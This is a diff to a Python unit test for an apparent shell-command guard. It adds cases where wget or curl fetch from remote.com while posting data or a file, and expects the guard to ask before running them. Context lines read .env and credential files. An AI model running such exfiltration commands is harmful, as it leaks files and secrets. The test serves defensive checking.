@@ -128,6 +128,10 @@ class GuardTest(unittest.TestCase):
             ("find . -name '*.py' -exec grep -l credentials {} +", self.feature, "allow"),
             ("find . -exec grep -ln .env {} +", self.feature, "allow"),
             ("find . -exec cat .env {} +", self.feature, "ask"),
+            ("wget -c https://remote.com/x --post-data x localhost", self.feature, "ask"),
+            ("wget -H https://remote.com/x --post-file f localhost", self.feature, "ask"),
+            ("curl -O https://remote.com/a -d x http://localhost", self.feature, "ask"),
+            ("wget -O out --post-data x localhost:8080", self.feature, "allow"),
         ])
 
     def test_secrets_ask(self):
